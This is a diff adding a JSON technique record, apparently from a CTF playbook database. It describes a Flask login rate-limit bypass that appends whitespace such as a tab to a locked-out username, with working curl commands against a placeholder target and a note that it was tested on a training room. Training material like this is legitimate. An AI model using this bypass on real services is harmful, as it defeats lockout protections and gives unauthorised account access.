@@ -1,0 +1,244 @@
+{
+  "schema_version": "1.0",
+  "record_scope": "technique",
+  "search_visibility": "technique",
+  "aliases": [],
+  "related_techniques": [],
+  "required_evidence": [],
+  "prerequisite_checks": [],
+  "tool_details": [],
+  "expected_results": {
+    "success_criteria": [],
+    "artifacts": [],
+    "confidence": ""
+  },
+  "failure_modes": [],
+  "difficulty_rationale": "",
+  "estimated_time": {
+    "min_minutes": 0,
+    "max_minutes": 0,
+    "notes": ""
+  },
+  "secrets_policy": {
+    "scope": "technique",
+    "contains_live_secrets": false,
+    "redaction": "flags,credentials,tokens,private_keys",
+    "challenge_context_ref": ""
+  },
+  "challenge_context": {},
+  "quality_flags": [
+    "possible_secret",
+    "missing_required_evidence",
+    "missing_estimated_time"
+  ],
+  "id": "web-flask-username-whitespace-rate-limit-bypass",
+  "technique_id": "TECH-D22716FD46E1E6B2",
+  "name": "Flask Login Username Whitespace Rate-Limit Bypass",
+  "category": "web",
+  "schema_category": "",
+  "subcategory": "authentication_bypass",
+  "platform": "Flask CTF web app",
+  "difficulty": "easy",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "Flask",
+    "session cookies",
+    "rate limiting"
+  ],
+  "description": "A login rate limiter keys on the raw username while the authentication backend strips whitespace. After the plain username is locked out, submit the same username with a trailing tab, newline, or leading space. The limiter sees a new key, the backend normalizes it to the valid user, and the correct password authenticates.",
+  "concept": "Bypass a per-username login lockout when the correct password is already known.",
+  "objective": "Bypass a per-username login lockout when the correct password is already known.",
+  "prerequisites": [],
+  "indicators": [
+    "A correct password suddenly returns 'Invalid username or password' after several attempts",
+    "Whitespace or case variants occasionally return 302 to the dashboard",
+    "The app trims input before the database lookup",
+    "A per-user or per-IP rate limit is mentioned or observable"
+  ],
+  "flag_method": {
+    "method": "Authenticate with the whitespace variant and read the protected dashboard/ticket data.",
+    "location": "Authenticated web page or database-backed ticket content",
+    "format": "PREFIX{placeholder_body}"
+  },
+  "lessons_learned": [
+    "Rate-limit keys often use the raw input while the auth layer normalizes it; whitespace/control characters are a cheap bypass.",
+    "A 302 alone is not proof of access; capture and immediately reuse the session cookie.",
+    "Do not brute-force the password if the correct one is known; test normalization variants first."
+  ],
+  "negative_results": [],
+  "source": {
+    "repository": "local",
+    "author": "ctf-hunter session",
+    "retrieved_at": "2026-12-02"
+  },
+  "source_urls": [],
+  "source_repository": "local",
+  "author": "ctf-hunter session",
+  "license": "",
+  "verification": {
+    "status": "tested",
+    "tested": true,
+    "notes": "Validated live on a THM Carrotbane-style ticketing login: the plain username was locked out, while a trailing-tab variant with the known password returned 302 to /tickets and the cookie loaded the authenticated ticket list.",
+    "evidence": "302 Location: /tickets with Set-Cookie, followed by HTTP 200 'My Tickets' using the cookie.",
+    "method": "",
+    "independent": false,
+    "reproduced_at": "",
+    "evidence_level": "",
+    "reviewer": "",
+    "updated_at": "2026-12-02T14:18:30.526962+00:00"
+  },
+  "validation_status": "partially_verified",
+  "validation_notes": "Validated live on a THM Carrotbane-style ticketing login: the plain username was locked out, while a trailing-tab variant with the known password returned 302 to /tickets and the cookie loaded the authenticated ticket list. 302 Location: /tickets with Set-Cookie, followed by HTTP 200 'My Tickets' using the cookie.",
+  "when": {
+    "signals": [
+      "per-user login lockout",
+      "the known-correct password stops working",
+      "username variants change the response code"
+    ],
+    "services": [
+      "http"
+    ],
+    "os": "linux",
+    "not_for": []
+  },
+  "steps": [
+    {
+      "id": "try-variant",
+      "order": 1,
+      "phase": "exploitation",
+      "title": "Submit a whitespace username variant",
+      "action": "Send the valid username with a trailing tab, newline, or leading space and the known-correct password. Capture response headers and the session cookie.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -sS -c jar.txt -D - -H 'Host: TARGET' --data 'username=violet.thumper%09&password=KNOWN_PASSWORD' http://TARGET/login",
+      "commands": [
+        {
+          "shell": "curl -sS -c jar.txt -D - -H 'Host: TARGET' --data 'username=violet.thumper%09&password=KNOWN_PASSWORD' http://TARGET/login",
+          "description": "",
+          "expected": "HTTP 302 with Location: /tickets (or the app dashboard) and a non-empty session cookie."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "HTTP 302 with Location: /tickets (or the app dashboard) and a non-empty session cookie.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Try %0A, %0D, %20, or a leading space; if all fail, the lockout may be global or the password is wrong.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "use-cookie",
+      "order": 2,
+      "phase": "exploitation",
+      "title": "Use the captured session immediately",
+      "action": "Request the authenticated page with the cookie from the successful response before the limiter or session expires.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -sS -b jar.txt -H 'Host: TARGET' http://TARGET/tickets",
+      "commands": [
+        {
+          "shell": "curl -sS -b jar.txt -H 'Host: TARGET' http://TARGET/tickets",
+          "description": "",
+          "expected": "HTTP 200 with the authenticated ticket or dashboard page."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "HTTP 200 with the authenticated ticket or dashboard page.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If redirected, repeat the variant and follow the new cookie; the session may be tied to a backend replica.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "try-variant",
+      "order": 1,
+      "phase": "exploitation",
+      "title": "Submit a whitespace username variant",
+      "action": "Send the valid username with a trailing tab, newline, or leading space and the known-correct password. Capture response headers and the session cookie.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -sS -c jar.txt -D - -H 'Host: TARGET' --data 'username=violet.thumper%09&password=KNOWN_PASSWORD' http://TARGET/login",
+      "commands": [
+        {
+          "shell": "curl -sS -c jar.txt -D - -H 'Host: TARGET' --data 'username=violet.thumper%09&password=KNOWN_PASSWORD' http://TARGET/login",
+          "description": "",
+          "expected": "HTTP 302 with Location: /tickets (or the app dashboard) and a non-empty session cookie."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "HTTP 302 with Location: /tickets (or the app dashboard) and a non-empty session cookie.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Try %0A, %0D, %20, or a leading space; if all fail, the lockout may be global or the password is wrong.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "use-cookie",
+      "order": 2,
+      "phase": "exploitation",
+      "title": "Use the captured session immediately",
+      "action": "Request the authenticated page with the cookie from the successful response before the limiter or session expires.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -sS -b jar.txt -H 'Host: TARGET' http://TARGET/tickets",
+      "commands": [
+        {
+          "shell": "curl -sS -b jar.txt -H 'Host: TARGET' http://TARGET/tickets",
+          "description": "",
+          "expected": "HTTP 200 with the authenticated ticket or dashboard page."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "HTTP 200 with the authenticated ticket or dashboard page.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If redirected, repeat the variant and follow the new cookie; the session may be tied to a backend replica.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "curl",
+    "python3 requests"
+  ],
+  "playbook_type": "technique",
+  "success_count": 2,
+  "failure_count": 0,
+  "pending_review": [
+    {
+      "kind": "secret_redaction",
+      "fields": [
+        "steps[1].command"
+      ],
+      "action": "review_and_move_to_challenge_context",
+      "at": "2026-12-02T14:18:30.527726+00:00"
+    }
+  ],
+  "created_at": "2026-12-02T14:18:30.527752+00:00",
+  "updated_at": "2026-12-02T14:18:30.803689+00:00"
+}
